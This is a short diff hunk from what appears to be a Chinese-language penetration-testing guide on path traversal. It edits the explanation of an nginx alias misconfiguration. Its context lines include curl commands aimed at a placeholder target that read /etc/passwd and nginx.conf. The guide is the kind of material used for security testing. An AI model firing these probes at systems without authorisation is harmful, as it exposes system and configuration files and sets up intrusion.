@@ -123,7 +123,7 @@ curl -sk --path-as-is "<TARGET>/api/file?path=..%2f..%2f..%2fetc%2fpasswd" # JSO
 curl -sk --path-as-is "<TARGET>/static../conf/nginx.conf"                  # nginx alias 不匹配
 curl -sk --path-as-is "<TARGET>/img/..%2f..%2f..%2fetc%2fpasswd"           # alias 后半段
 ```
-alias 命中的前提：`location /static { alias <WORKDIR>/static/; }` 且 location 与 alias 结尾斜线不一致，`/static../` 被拼成 `<WORKDIR>/static/../`。
+alias 命中的前提：`location /static { alias /home/www/static/; }` 且 location 与 alias 结尾斜线不一致，`/static../` 被拼成 `/home/www/static/../`。
 
 ### 3.7 读到的内容转成资产（只取字段，不搬整份配置）
 ```bash
